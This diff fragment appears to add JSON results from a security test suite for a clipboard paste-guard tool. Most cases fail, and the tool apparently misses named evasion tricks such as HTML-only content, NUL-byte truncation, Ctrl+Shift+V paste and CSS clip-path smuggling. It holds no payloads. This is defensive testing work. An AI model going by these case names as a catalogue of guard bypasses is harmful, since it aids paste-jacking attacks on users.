+            "id": "CLIP_31_BENIGN_MULTIMIME_CONSISTENT_HTML_PLAIN",
+            "category": "benign_normal_workflows",
+            "is_benign": true,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 10,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 102,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_32_BENIGN_DEVELOPER_PIPE_COPYOUT",
+            "category": "benign_normal_workflows",
+            "is_benign": true,
+            "display_backend": "x11",
+            "passed": true,
+            "failures": [],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 12,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 102,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {
+              "primary_attempt": {
+                "allowed": true,
+                "verdict_tier": "T0",
+                "explicit_override_used": false,
+                "reason": "Copied sanitized T0 command to CLIPBOARD.",
+                "sanitized_text": "find src/ -name \"*.py\" | sort | head -n 12",
+                "stripped_hazards": [],
+                "written_to_clipboard": true
+              }
+            }
+          },
+          {
+            "id": "CLIP_33_HTML_ONLY_EMPTY_PLAIN_BYPASS",
+            "category": "whitebox_audit_bypasses",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": false,
+            "failures": [
+              "Pango.parse_markup FAILED on verdict_hero.recommendation: Error: g-markup-error-quark: Error on line 1: Entity did not end with a semicolon; most likely you used an ampersand character without intending to start an entity — escape ampersand as &amp; (2)",
+              "Expected non-empty capture from clipboard/HTML, got captured_text=''",
+              "verdict_hero.tier='T0' below expected min_tier='T3'"
+            ],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": true,
+            "primary_distinct_raw": false,
+            "captured_selection": "NONE",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 10,
+            "pango_parse_markup_errors": [
+              {
+                "field": "verdict_hero.recommendation",
+                "error": "Error: g-markup-error-quark: Error on line 1: Entity did not end with a semicolon; most likely you used an ampersand character without intending to start an entity — escape ampersand as &amp; (2)"
+              }
+            ],
+            "max_visual_line_chars": 80,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_34_NUL_BYTE_READBACK_TRUNCATION_BYPASS",
+            "category": "whitebox_audit_bypasses",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": false,
+            "failures": [
+              "initial_scrub_status='VERIFIED_EMPTY' != expected 'SCRUB_FAILED_STILL_PRESENT'",
+              "initial_scrub_verified=True != expected False"
+            ],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [
+              "klipper"
+            ],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 22,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 338,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_35_DELAYED_RESURRECTION_AND_PRIMARY_SYNC_RACE",
+            "category": "whitebox_audit_bypasses",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": false,
+            "failures": [
+              "initial_scrub_status='VERIFIED_EMPTY' != expected 'SCRUB_FAILED_STILL_PRESENT'",
+              "initial_scrub_verified=True != expected False"
+            ],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [
+              "copyq"
+            ],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 18,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 271,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_36_GTK_POPUP_MENU_AND_INPUT_COPYOUT_BYPASS",
+            "category": "whitebox_audit_bypasses",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": false,
+            "failures": [
+              "GTK input_view missing mandatory copy-out guard hook: self.input_view.connect(\"copy-clipboard\"",
+              "GTK input_view missing mandatory copy-out guard hook: self.input_view.connect(\"cut-clipboard\"",
+              "GTK input_view missing mandatory copy-out guard hook: self.input_view.connect(\"populate-popup\"",
+              "preview populate-popup left 'Cu_t' enabled on T4 command (mnemonic bypass)",
+              "preview populate-popup left '_Paste' enabled on T4 command (mnemonic bypass)",
+              "preview populate-popup left raw 'Cu_t' enabled on T0 command (bypasses copy-out sanitizer)",
+              "preview populate-popup left raw '_Copy' enabled on T0 command (bypasses copy-out sanitizer)",
+              "preview populate-popup left raw '_Paste' enabled on T0 command (bypasses copy-out sanitizer)"
+            ],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 14,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 117,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_37_CTRL_SHIFT_V_INTAKE_BYPASS",
+            "category": "whitebox_audit_bypasses",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": false,
+            "failures": [
+              "GTK _on_input_key_press failed to intercept Ctrl+Shift+V terminal paste shortcut"
+            ],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 17,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 154,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_38_PANGO_ENTITY_SPLIT_WRAP_AND_TRUNC_CRASH",
+            "category": "whitebox_audit_bypasses",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": false,
+            "failures": [
+              "Pango.parse_markup FAILED on safe_preview.text: Error: g-markup-error-quark: Error on line 1: Entity name “l\nt” is not known (2)",
+              "Pango.parse_markup FAILED on 64KiB truncation boundary: Error: g-markup-error-quark: Error on line 128: Entity did not end with a semicolon; most likely you used an ampersand character without intending to start an entity — escape ampersand as &amp; (2)"
+            ],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 22,
+            "pango_parse_markup_errors": [
+              {
+                "field": "safe_preview.text",
+                "error": "Error: g-markup-error-quark: Error on line 1: Entity name “l\nt” is not known (2)"
+              },
+              {
+                "field": "truncation_entity_probe",
+                "error": "Error: g-markup-error-quark: Error on line 128: Entity did not end with a semicolon; most likely you used an ampersand character without intending to start an entity — escape ampersand as &amp; (2)"
+              }
+            ],
+            "max_visual_line_chars": 512,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          },
+          {
+            "id": "CLIP_39_MODERN_CSS_CLIPPATH_TRANSFORM_SMUGGLING",
+            "category": "whitebox_audit_bypasses",
+            "is_benign": false,
+            "display_backend": "x11",
+            "passed": false,
+            "failures": [
+              "mime_divergence_detected=False != expected True"
+            ],
+            "initial_scrub_status": "VERIFIED_EMPTY",
+            "initial_scrub_verified": true,
+            "post_focus_scrub_status": null,
+            "detected_managers": [],
+            "mime_divergence_detected": false,
+            "primary_distinct_raw": false,
+            "captured_selection": "CLIPBOARD",
+            "wayland_false_clean": false,
+            "unconfirmed_dangerous_copyout": false,
+            "benign_breakage": false,
+            "raw_pango_or_ctrl_leaks": 0,
+            "pango_parse_markup_strings_checked": 19,
+            "pango_parse_markup_errors": [],
+            "max_visual_line_chars": 154,
+            "max_preview_combining_run": 0,
+            "gtk_textbuf_ok": true,
+            "copyout": {}
+          }
+        ]
+      }
+    }
+  }
+}
